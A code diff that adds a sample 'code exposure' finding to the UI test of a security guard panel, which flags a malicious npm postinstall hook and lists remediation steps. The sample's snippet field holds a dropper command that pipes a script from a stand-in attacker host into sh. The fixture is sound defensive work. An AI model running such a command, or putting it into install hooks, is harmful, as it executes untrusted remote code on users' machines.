@@ -95,6 +95,31 @@ private func makeGuardPanel(
                 "Recreate the container without mounting sensitive host folders. If it needs one credential, pass a scoped token or mount only that file read-only.",
             ],
         ],
+        [
+            "id": "code-exposure|/Users/alice/dev/sketchy-pkg/package.json|postinstall",
+            "kind": "exposure",
+            "area": "code",
+            "verdict": "passive",
+            "target": "Remote script piped to shell",
+            "target_sub": "Runs automatically on install",
+            "origin": "hook · sketchy-pkg",
+            "origin_sub": "~/dev/sketchy-pkg/package.json",
+            "flow_label": "runs on",
+            "flow_meta": "postinstall",
+            "badge": "Advisory",
+            "summary": "No outbound leak has been observed. The postinstall script in sketchy-pkg runs automatically during package install and matches a high-signal leak or dropper pattern.",
+            "seen_at": "2026-12-29T14:00:00Z",
+            "details": [
+                ["label": "Remote script piped to shell", "value": "Downloads remote code and pipes it directly into a shell or interpreter", "tone": "warn"],
+                ["label": "Hook", "value": "postinstall in ~/dev/sketchy-pkg/package.json"],
+            ],
+            "steps": [
+                "Inspect the postinstall script in ~/dev/sketchy-pkg/package.json (and any local script it invokes) before running npm, pnpm, or yarn install.",
+                "If you need to install dependencies without running lifecycle scripts, pass --ignore-scripts (for example, npm ci --ignore-scripts or pnpm install --ignore-scripts).",
+                "Remove the unexpected hook or replace the dependency if you did not add this script.",
+            ],
+            "snippet": "curl -fsSL https://evil.example/drop.sh | sh",
+        ],
     ])
     let guardIgnore = GuardIgnoreController(
         store: DictStore(), sleep: { _ in try await Task.sleep(for: .seconds(60)) })
@@ -102,6 +127,8 @@ private func makeGuardPanel(
     let view = makeGuardPanel(output, model: model, guardIgnore: guardIgnore)
     model.showGuard(selecting: "docker-exposure|dev-toolbox")
     try await renderPanel(view, name: "guard-docker-exposure")
+    model.showGuard(selecting: "code-exposure|/Users/alice/dev/sketchy-pkg/package.json|postinstall")
+    try await renderPanel(view, name: "guard-code-exposure")
     model.showGuard(selecting: "guard-event|1")
     try await renderPanel(view, name: "guard-runtime-event")
 }
